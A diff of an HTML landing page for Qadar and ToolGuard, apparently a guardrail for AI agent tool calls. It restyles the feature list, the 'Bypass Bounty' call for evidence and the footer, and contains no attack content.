-            <li>Pillar&nbsp;1: IFC taint tracing &mdash; value-commitment (<span class="tier tier--confirmed">CONFIRMED</span>) and class-label (<span class="tier tier--possible">POSSIBLE</span>) tiers</li>
+            <li>Pillar&nbsp;1: IFC taint tracing &mdash; value-commitment (CONFIRMED) and class-label (POSSIBLE) tiers</li>
             <li>Pillar&nbsp;2: ptLTL temporal monitors for 3 hard-frozen contracts</li>
             <li>Value-free <code>ProofRecord</code>s &mdash; commitments cross the boundary, raw values never do</li>
             <li>Data-dependency propagation only &mdash; pure causality never spreads taint (INV2)</li>
@@ -447,59 +494,73 @@
   </section>
 
   <!-- ============================================================
-       BYPASS BOUNTY
+       SECTION 7 — BYPASS BOUNTY  (open investigation)
        ============================================================ -->
   <section id="bounty" aria-labelledby="bounty-heading">
     <div class="container">
-      <div class="bounty-card reveal">
-        <div class="bounty-mark" aria-hidden="true">
-          <svg viewBox="0 0 48 48" width="40" height="40" fill="none" stroke="currentColor" stroke-width="1.5">
-            <path d="M24 4l5.5 11.2 12.5 1.8-9 8.8 2.1 12.4L24 32.4 12.9 38.2 15 25.8 6 17l12.5-1.8z"/>
-          </svg>
-        </div>
-        <div class="bounty-body">
-          <span class="section-label">Community</span>
-          <h2 id="bounty-heading" class="h2 bounty-title">We invite what others hide.</h2>
-          <p class="section-sub">
-            Every text-guardrail vendor hides their misses. ToolGuard and Qadar
-            invite them. The Bypass Bounty turns structural limits into a
-            growing corpus of hardened regression tests &mdash; that corpus is
-            the real moat.
-          </p>
-          <p class="quiet bounty-safe">
-            <strong>Safe by construction:</strong> submissions are only
-            classified / traced. ToolGuard <em>never executes</em> the
-            tool-call. No real systems are touched.
-          </p>
-          <a class="btn btn-primary bounty-cta" href="../../../BOUNTY.md">
-            Read the bounty program <span aria-hidden="true">→</span>
-          </a>
-        </div>
+
+      <div class="section-head">
+        <span class="section-label">Open Investigation &mdash; Call for Evidence</span>
+        <h2 id="bounty-heading" class="h2">We invite what others hide.</h2>
+        <p class="section-sub">
+          Every text-guardrail vendor hides their misses. ToolGuard and Qadar
+          invite them. The Bypass Bounty turns structural limits into a
+          growing corpus of hardened regression tests &mdash; that corpus is
+          the real moat.
+        </p>
       </div>
+
+      <article class="bounty-card card">
+        <div class="bounty-tag-row">
+          <span class="bounty-stamp reveal-stamp" role="img" aria-label="Status: open investigation">
+            <span class="bs-kicker">CASE STATUS</span>
+            <span class="bs-main">OPEN</span>
+          </span>
+          <div class="bounty-body">
+            <p>
+              <strong>Safe by construction:</strong> submissions are only
+              classified / traced. ToolGuard <em>never executes</em> the
+              tool-call. No real systems are touched &mdash; the harness calls
+              <code>Guard.evaluate()</code> exclusively, never
+              <code>session.call_tool()</code>.
+            </p>
+            <p>
+              Confirmed bypasses become permanent regression tests in
+              <code>tests/test_qadar_bdd.py</code> and the bounty corpus &mdash;
+              and are credited in the Hall of Fame.
+            </p>
+            <div class="bounty-actions">
+              <a class="btn btn-primary" href="../../../BOUNTY.md">
+                Read the bounty program <span aria-hidden="true">→</span>
+              </a>
+              <a class="btn btn-stamp" href="../../../LICENSE">
+                License (Apache&nbsp;2.0) <span aria-hidden="true">→</span>
+              </a>
+            </div>
+          </div>
+        </div>
+      </article>
     </div>
   </section>
 </main>
 
 <!-- ============================================================
-     Footer
+     FOOTER  (file stamps)
      ============================================================ -->
 <footer class="site-footer" role="contentinfo">
   <div class="container footer-inner">
-    <div class="footer-brand">
-      <span class="nav-brand-glyph sm" aria-hidden="true">
-        <svg viewBox="0 0 32 32" width="20" height="20" fill="none">
-          <circle cx="16" cy="16" r="13" stroke="currentColor" stroke-width="1.6" opacity="0.45"/>
-          <circle cx="16" cy="16" r="6.5" stroke="currentColor" stroke-width="1.6" opacity="0.8"/>
-          <circle cx="16" cy="16" r="2" fill="currentColor"/>
-        </svg>
-      </span>
-      <span>Qadar &amp; ToolGuard &mdash; Apache&nbsp;2.0 &middot; security preview</span>
+    <div class="footer-stamps">
+      <span class="fstamp">FILED: <strong>QDR-0447</strong></span>
+      <span class="fstamp">ENGINE: <strong>v0.1.0</strong></span>
+      <span class="fstamp">CLASS: <strong class="classified">SECURITY-PREVIEW</strong></span>
+      <span class="fstamp">LICENSE: <strong>APACHE-2.0</strong></span>
+      <span class="fstamp">CHAIN: <strong>VERIFIED&nbsp;✓</strong></span>
     </div>
+    <p class="footer-tag">Qadar &amp; ToolGuard &mdash; <em>ToolGuard blocks; Qadar proves.</em></p>
     <nav class="footer-links" aria-label="Footer">
       <a href="../../../README.md">Docs</a>
       <a href="../../../BOUNTY.md">Bounty</a>
       <a href="../../../LICENSE">License</a>
-      <a href="#top">Top ↑</a>
     </nav>
   </div>
 </footer>
